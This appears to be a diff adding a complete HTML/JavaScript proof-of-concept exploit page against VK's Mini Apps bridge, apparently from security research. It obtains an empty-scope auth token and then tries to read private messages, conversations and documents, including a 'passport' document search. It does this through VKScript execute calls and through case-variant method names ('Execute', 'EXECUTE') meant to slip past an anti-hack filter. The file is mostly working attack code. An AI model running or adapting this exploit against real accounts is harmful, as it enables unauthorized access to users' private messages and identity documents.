@@ -1,0 +1,182 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>VKScript Message Access PoC</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:#0a0a0a;color:#e0e0e0;font-family:monospace;padding:8px;font-size:12px}
+h2{color:#ff4444;font-size:14px;margin:8px 0 4px}
+.card{background:#1a1a1a;border:1px solid #333;border-radius:6px;padding:8px;margin:4px 0}
+.ok{color:#4caf50}.err{color:#f44336}.warn{color:#ff9800}.crit{color:#ff1744;font-weight:bold}
+pre{white-space:pre-wrap;word-break:break-all;max-height:200px;overflow-y:auto;background:#111;padding:4px;border-radius:4px;margin:4px 0}
+button{background:#ff4444;color:#fff;border:none;padding:6px 12px;border-radius:4px;margin:2px;cursor:pointer;font-family:monospace}
+button:hover{background:#ff6666}
+button.sec{background:#ff9800}
+button.low{background:#666}
+#log{max-height:300px;overflow-y:auto}
+.ts{color:#666;font-size:10px}
+</style>
+</head>
+<body>
+<h2>VKScript Execute → Message Access PoC</h2>
+<p class="warn">Finding #29: ch50.java passes method+params unfiltered. kei0.java anti-hack catches only "execute." with dot.</p>
+
+<div class="card">
+<b>Step 1: Get Token (scope="")</b><br>
+<button onclick="getToken()">Get Empty-Scope Token</button>
+<div id="tokenResult"></div>
+</div>
+
+<div class="card">
+<b>Step 2: VKScript Execute Tests</b><br>
+<button onclick="testExec('return API.messages.getConversations({count:5});')">messages.getConversations</button>
+<button onclick="testExec('return API.messages.getHistory({count:5,peer_id:1});')">messages.getHistory</button>
+<button onclick="testExec('return API.messages.get({count:5});')" class="sec">messages.get (deprecated)</button>
+<button onclick="testExec('return API.messages.search({q:\"test\",count:5});')" class="sec">messages.search</button>
+<button onclick="testExec('return API.docs.get({count:5});')">docs.get</button>
+<button onclick="testExec('return API.docs.search({q:\"passport\",count:5});')" class="sec">docs.search</button>
+<button onclick="testExec('return API.messages.getLongPollServer({});')" class="sec">getLongPollServer</button>
+<button onclick="testExec('return {u:API.users.get({}),c:API.account.getCounters({})};')" class="low">verify: users+counters</button>
+</div>
+
+<div class="card">
+<b>Step 3: Direct API (CallAPIMethod bypass)</b><br>
+<button onclick="testDirect('messages.getConversations',{count:5})">Direct messages.getConversations</button>
+<button onclick="testDirect('messages.getHistory',{count:5,peer_id:1})">Direct messages.getHistory</button>
+<button onclick="testDirect('messages.get',{count:5})">Direct messages.get</button>
+<button onclick="testDirect('docs.get',{count:5})">Direct docs.get</button>
+</div>
+
+<div class="card">
+<b>Step 4: execute with dot bypass attempts</b><br>
+<button onclick="testMethod('execute')">execute (no dot)</button>
+<button onclick="testMethod('execute.getConvos')" class="sec">execute.getConvos (custom stored)</button>
+<button onclick="callBridge('VKWebAppCallAPIMethod',{method:'Execute',params:{code:'return API.messages.getConversations({count:5});',v:'5.131'}})">Execute (capital E)</button>
+<button onclick="callBridge('VKWebAppCallAPIMethod',{method:'EXECUTE',params:{code:'return 1;',v:'5.131'}})">EXECUTE (all caps)</button>
+</div>
+
+<h2>Results Log</h2>
+<div id="log"></div>
+
+<script>
+var token = null;
+var reqId = 0;
+var pending = {};
+
+function log(msg, cls) {
+  var d = document.getElementById('log');
+  var t = new Date().toLocaleTimeString();
+  d.innerHTML = '<div class="'+(cls||'')+'"><span class="ts">['+t+']</span> '+msg+'</div>' + d.innerHTML;
+}
+
+function callBridge(method, params) {
+  var id = ++reqId;
+  pending[id] = method;
+  var ev = {detail:{type:method,data:JSON.stringify(Object.assign({request_id:id},params))}};
+  log('→ '+method+': '+JSON.stringify(params).substring(0,200), 'warn');
+
+  if (window.AndroidBridge && window.AndroidBridge.callMethod) {
+    window.AndroidBridge.callMethod(method, JSON.stringify(Object.assign({request_id:id},params)));
+  } else {
+    var e = new CustomEvent('VKWebAppCallMethod', ev);
+    document.dispatchEvent(e);
+  }
+  return id;
+}
+
+function getToken() {
+  callBridge('VKWebAppGetAuthToken', {app_id: 54931744, scope: ''});
+}
+
+function testExec(code) {
+  if (!token) {
+    log('No token yet - getting one first...', 'warn');
+    getToken();
+    setTimeout(function(){ testExec(code); }, 2000);
+    return;
+  }
+  callBridge('VKWebAppCallAPIMethod', {
+    method: 'execute',
+    params: {code: code, v: '5.131', access_token: token}
+  });
+}
+
+function testDirect(method, params) {
+  if (!token) {
+    log('No token yet - getting one first...', 'warn');
+    getToken();
+    setTimeout(function(){ testDirect(method, params); }, 2000);
+    return;
+  }
+  params.v = '5.131';
+  params.access_token = token;
+  callBridge('VKWebAppCallAPIMethod', {method: method, params: params});
+}
+
+function testMethod(method) {
+  if (!token) {
+    log('No token yet', 'warn');
+    getToken();
+    setTimeout(function(){ testMethod(method); }, 2000);
+    return;
+  }
+  callBridge('VKWebAppCallAPIMethod', {
+    method: method,
+    params: {code: 'return API.messages.getConversations({count:3});', v: '5.131', access_token: token}
+  });
+}
+
+function handleEvent(e) {
+  var data;
+  try { data = typeof e.detail === 'string' ? JSON.parse(e.detail) : e.detail; } catch(x) { data = e.detail; }
+  var type = data && data.type || e.type || 'unknown';
+  var d = data && data.data ? (typeof data.data === 'string' ? JSON.parse(data.data) : data.data) : data;
+
+  if (type.indexOf('Result') > -1 || type.indexOf('result') > -1) {
+    if (type === 'VKWebAppGetAuthTokenResult') {
+      token = d.access_token || d.token;
+      document.getElementById('tokenResult').innerHTML =
+        '<span class="ok">TOKEN: '+((token||'').substring(0,30))+'...</span>';
+      log('TOKEN obtained: '+(token||'').substring(0,40)+'...', 'ok');
+    }
+
+    if (type === 'VKWebAppCallAPIMethodResult') {
+      var resp = d.response || d;
+      var str = JSON.stringify(resp, null, 2);
+      var isMsgData = str.indexOf('message') > -1 || str.indexOf('conversation') > -1 ||
+                      str.indexOf('body') > -1 || str.indexOf('text') > -1;
+      if (isMsgData) {
+        log('<b class="crit">MESSAGE DATA FOUND:</b><pre>'+esc(str.substring(0,2000))+'</pre>', 'crit');
+      } else {
+        log('<b>API OK:</b><pre>'+esc(str.substring(0,1000))+'</pre>', 'ok');
+      }
+    }
+  }
+
+  if (type.indexOf('Failed') > -1 || type.indexOf('Error') > -1 || type.indexOf('error') > -1) {
+    var err = d.error_data || d.error || d;
+    log('<b>DENIED:</b> '+type+': <pre>'+esc(JSON.stringify(err).substring(0,500))+'</pre>', 'err');
+  }
+}
+
+function esc(s) { return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+
+['VKWebAppGetAuthTokenResult','VKWebAppGetAuthTokenFailed',
+ 'VKWebAppCallAPIMethodResult','VKWebAppCallAPIMethodFailed',
+ 'VKWebAppEvent'].forEach(function(ev) {
+  window.addEventListener(ev, handleEvent);
+  document.addEventListener(ev, handleEvent);
+});
+
+if (window.addEventListener) {
+  window.addEventListener('message', function(e) {
+    try { handleEvent({detail: typeof e.data === 'string' ? JSON.parse(e.data) : e.data, type:'message'}); } catch(x){}
+  });
+}
+
+log('VKScript Message Access PoC loaded. Click "Get Token" first.', 'warn');
+</script>
+</body>
+</html>
